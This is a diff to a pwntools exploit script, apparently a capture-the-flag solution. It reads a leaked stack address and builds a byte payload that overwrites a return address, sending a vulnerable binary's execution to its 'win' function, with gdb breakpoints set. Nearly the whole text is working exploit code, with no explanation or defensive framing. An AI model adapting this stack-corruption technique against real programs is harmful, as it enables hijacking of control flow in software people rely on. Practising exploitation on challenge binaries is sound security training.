@@ -24,7 +24,7 @@ def conn(exploit_target=0) -> remote | process:
             binary_name,
             gdbscript="""
         b main
-        b *vuln+0xae
+        b *vuln+168
         c
         """,
         )
@@ -44,21 +44,28 @@ elf = ELF(binary_name)
 def exploit(io: remote | process):
     try:
         io.recvuntil(b"swap point is ")
-        stack = int(io.readline()[:-1], 16)
+        swap_point = int(io.readline()[:-1], 16)
 
         swap_point_offset = 0x10
-        return_addr_offset = 0x28
+        return_addr_offset = 0x18
+        swap_num = 0x30
 
-        print(hex(stack))
+        print(hex(swap_point))
 
-        payload = b"a" * 0x10
-        payload += p8((stack + swap_point_offset - 0x11) & 0xFF)
-        payload += p8((stack + swap_point_offset - 0x12) & 0xFF)
-        payload += p8((stack + return_addr_offset - 0x13) & 0xFF)
+        payload = b"a" * swap_point_offset
+        for i in range(swap_num - swap_point_offset - 2):
+            payload += p8((swap_point - i - 1) & 0xFF)
+
+        payload += p8(
+            (swap_point + return_addr_offset - (swap_num - swap_point_offset - 2) - 1)
+            & 0xFF
+        )
         payload += p8((elf.symbols["win"] + 1) & 0xFF)
 
-        assert len(payload) == 20
-        assert stack & 0xFF <= 0xFF - return_addr_offset - 0x13
+        assert len(payload) == swap_num
+        assert swap_point & 0xFF <= 0xFF - (
+            return_addr_offset - (swap_num - swap_point_offset - 2) - 1
+        )
 
         io.sendlineafter(b": ", payload)
 
